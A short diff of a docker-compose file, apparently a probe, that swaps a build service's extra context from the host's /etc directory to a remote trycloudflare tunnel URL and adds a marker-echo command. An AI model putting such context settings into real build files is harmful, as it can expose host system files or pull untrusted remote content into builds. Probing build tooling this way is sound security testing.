@@ -4,6 +4,6 @@ services:
       context: .
       dockerfile: Dockerfile
       additional_contexts:
-        x: "oci-layout:///etc"
+        x: "https://adaptive-utah-insights-hansen.trycloudflare.com/selftest"
     command: ["sh","-c","echo ===ADDCTX_RT===; sleep 5"]
     expose: ["8000"]
